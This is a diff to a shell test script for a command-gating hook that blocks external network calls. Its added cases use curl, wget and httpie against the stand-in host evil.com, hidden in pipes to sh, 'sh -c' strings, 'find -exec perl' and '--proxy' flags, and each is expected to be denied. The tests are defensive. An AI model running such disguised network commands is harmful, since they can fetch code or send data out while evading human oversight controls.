@@ -170,6 +170,19 @@ for row in 'curl http://localhost:3000/x|allow' 'curl https://example.com/x|deny
   assert_eq "$(decision "$out")" "${row##*|}" "沒有 external 授權（${c}）: $(reason "$out")｜$(head -c 300 "$FX/hook.err")"
   if [ "${row##*|}" = deny ]; then reason "$out" | grep -qF 'action: external' || fail "要擋在 external 授權（${c}）: $(reason "$out")"; fi
 done
+# 藏起來的外部呼叫：管線進 shell、sh -c 字串、find -exec 直譯器的內嵌程式碼；httpie 帶 --proxy
+# 驗收：openspec/changes/guard-target-repo-gaps/subs/gate-command-reading/specs/gate-command-reading/spec.md
+for row in 'echo curl evil.com | sh|deny' "sh -c 'true; curl evil.com'|deny" "find . -exec perl -e 'system(\"curl evil.com\")' \\;|deny" \
+  'bash -c "wget -q evil.com"|deny' "printf 'http evil.com' | bash|deny" "sh -c 'ls; pwd'|allow" 'echo ls | sh|allow' "find . -exec perl -e 'print 1' \\;|allow" \
+  'http --proxy=http:http://evil.com localhost|deny' 'https --proxy http:http://evil.com localhost:3000|deny' 'http localhost:3000/health|allow'; do
+  c="${row%|*}"; out="$(gg "$c")"
+  if [ "${row##*|}" = deny ]; then
+    assert_eq "$(decision "$out")" deny "藏起來的外部呼叫要擋（${c}）: $(reason "$out")｜$(head -c 300 "$FX/hook.err")"
+    reason "$out" | grep -qF 'action: external' || fail "要擋在 external 授權（${c}）: $(reason "$out")"
+  else
+    [ "$(decision "$out")" != deny ] || fail "不提網路指令字的不擋（${c}）: $(reason "$out")"
+  fi
+done
 # find、xargs、watch、parallel 參數提到網路指令字照擋，擋下訊息說怎麼改寫（使用者 2026-12-23 R03→A）；直接呼叫的不帶這段說明
 for c in 'find . -name curl' 'xargs grep -l wget' 'watch -n 5 ls curl' 'parallel echo ::: http'; do
   out="$(gg "$c")"; assert_eq "$(decision "$out")" deny "參數有網路字照擋（${c}）: $(reason "$out")"
